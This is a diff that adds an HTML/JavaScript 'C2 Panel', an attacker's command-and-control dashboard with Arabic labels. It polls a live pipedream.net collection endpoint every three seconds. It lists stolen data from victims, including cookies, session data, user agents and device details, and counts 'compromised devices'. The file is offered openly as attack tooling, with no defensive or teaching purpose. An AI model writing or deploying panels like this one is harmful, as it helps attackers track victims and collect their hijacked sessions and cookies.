@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>C2 Panel - لوحة التحكم</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #0a0a1a;
+            color: #fff;
+            padding: 20px;
+        }
+        .container {
+            max-width: 900px;
+            margin: 20px auto;
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 16px;
+            border: 1px solid #2a2a4a;
+        }
+        h1 { color: #e94560; text-align: center; margin-bottom: 20px; }
+        .status-bar {
+            background: #0f0f20;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+        }
+        .status-item {
+            color: #888;
+            font-size: 13px;
+        }
+        .status-item .value {
+            color: #4CAF50;
+            font-weight: bold;
+        }
+        .card {
+            background: #0f0f20;
+            padding: 15px 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            border-left: 4px solid #e94560;
+        }
+        .card .label { color: #888; font-size: 12px; text-transform: uppercase; }
+        .card .value { color: #fff; font-size: 15px; margin-top: 5px; word-break: break-all; }
+        .card .value.important { color: #4CAF50; font-weight: bold; }
+        .timestamp { color: #555; font-size: 12px; text-align: center; margin-top: 20px; }
+        .log-entry {
+            background: #0a0a18;
+            padding: 8px 12px;
+            border-radius: 6px;
+            margin-bottom: 5px;
+            font-family: monospace;
+            font-size: 13px;
+            color: #aaa;
+            border-left: 3px solid #e94560;
+        }
+        .log-entry .time { color: #666; }
+        .log-entry .type { color: #4CAF50; }
+        .log-entry .data { color: #fff; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>🎮 C2 Panel - لوحة التحكم</h1>
+
+    <div class="status-bar">
+        <span class="status-item">📱 الأجهزة المخترقة: <span class="value" id="devices">0</span></span>
+        <span class="status-item">📊 الحزم المستلمة: <span class="value" id="packets">0</span></span>
+        <span class="status-item">🕒 آخر اتصال: <span class="value" id="lastSeen">-</span></span>
+        <span class="status-item">🔴 الحالة: <span class="value" style="color:#4CAF50;" id="status">متصل</span></span>
+    </div>
+
+    <div id="dataContainer">
+        <div class="card">
+            <div class="label">⏳ في انتظار وصول البيانات...</div>
+        </div>
+    </div>
+
+    <div id="logContainer">
+        <div class="log-entry">
+            <span class="time">[${new Date().toLocaleTimeString()}]</span>
+            <span class="type">[SYSTEM]</span>
+            <span class="data">C2 Panel جاهز للعمل</span>
+        </div>
+    </div>
+
+    <div class="timestamp" id="timestamp"></div>
+</div>
+
+<script>
+const C2_SERVER = 'https://eoevodiiaqv36r5.m.pipedream.net';
+let packetCount = 0;
+let devices = new Set();
+
+async function fetchData() {
+    try {
+        const response = await fetch(C2_SERVER);
+        const data = await response.json();
+        if (data && data.type) {
+            displayData(data);
+            packetCount++;
+            document.getElementById('packets').textContent = packetCount;
+            
+            if (data.type === 'device_info' || data.type === 'session') {
+                devices.add(data.data?.userAgent || 'unknown');
+                document.getElementById('devices').textContent = devices.size;
+            }
+            
+            document.getElementById('lastSeen').textContent = new Date().toLocaleTimeString();
+            addLog(data);
+        }
+    } catch (error) {
+        document.getElementById('status').textContent = '⚠️ في انتظار البيانات';
+        document.getElementById('status').style.color = '#e94560';
+    }
+}
+
+function displayData(data) {
+    const container = document.getElementById('dataContainer');
+    const card = document.createElement('div');
+    card.className = 'card';
+    
+    const label = document.createElement('div');
+    label.className = 'label';
+    const labels = {
+        'type': '📌 نوع البيانات',
+        'stage': '🎯 المرحلة',
+        'status': '📊 الحالة',
+        'userAgent': '🌐 المتصفح',
+        'platform': '💻 النظام',
+        'language': '🌍 اللغة',
+        'screen': '🖥️ الشاشة',
+        'timezone': '🕐 المنطقة',
+        'cookies': '🍪 الكوكيز',
+        'data': '📦 البيانات',
+        'timestamp': '⏰ التوقيت'
+    };
+    label.textContent = labels[data.type] || data.type;
+    
+    const value = document.createElement('div');
+    value.className = 'value';
+    value.textContent = typeof data === 'object' ? JSON.stringify(data, null, 2) : data;
+    
+    card.appendChild(label);
+    card.appendChild(value);
+    container.prepend(card);
+}
+
+function addLog(data) {
+    const container = document.getElementById('logContainer');
+    const entry = document.createElement('div');
+    entry.className = 'log-entry';
+    const time = new Date().toLocaleTimeString();
+    entry.innerHTML = `
+        <span class="time">[${time}]</span>
+        <span class="type">[${data.type || 'UNKNOWN'}]</span>
+        <span class="data">${JSON.stringify(data).substring(0, 100)}${JSON.stringify(data).length > 100 ? '...' : ''}</span>
+    `;
+    container.prepend(entry);
+    if (container.children.length > 50) {
+        container.removeChild(container.lastChild);
+    }
+}
+
+fetchData();
+setInterval(fetchData, 3000);
+</script>
+</body>
+</html>
